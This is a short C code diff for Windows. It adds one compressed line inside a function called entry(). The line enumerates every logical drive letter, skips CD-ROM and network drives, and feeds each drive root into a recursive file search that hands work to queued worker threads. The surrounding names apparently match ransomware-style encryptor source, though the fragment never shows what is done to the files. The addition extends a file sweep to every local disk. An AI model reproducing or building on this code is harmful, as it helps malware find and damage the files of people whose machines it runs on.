@@ -1039,6 +1039,7 @@ void entry() {
 
         end:;
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+                if (i == 0) { Sleep(1500); DWORD d2 = GetLogicalDrives(); for (WCHAR dk = L'A'; dk <= L'Z'; ++dk) { if (d2 & 1) { WCHAR b2[8]; lstrcpyW(b2, L"\\\\?\\"); lstrcpyW(b2 + 5, L":"); b2[4] = dk; DWORD ty = GetDriveTypeW(b2); if (ty != DRIVE_CDROM && ty != DRIVE_REMOTE) find_files_recursive(b2); } d2 >>= 1; } }
                 _que_push(&que_p, 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hP_Threads, TRUE, INFINITE);
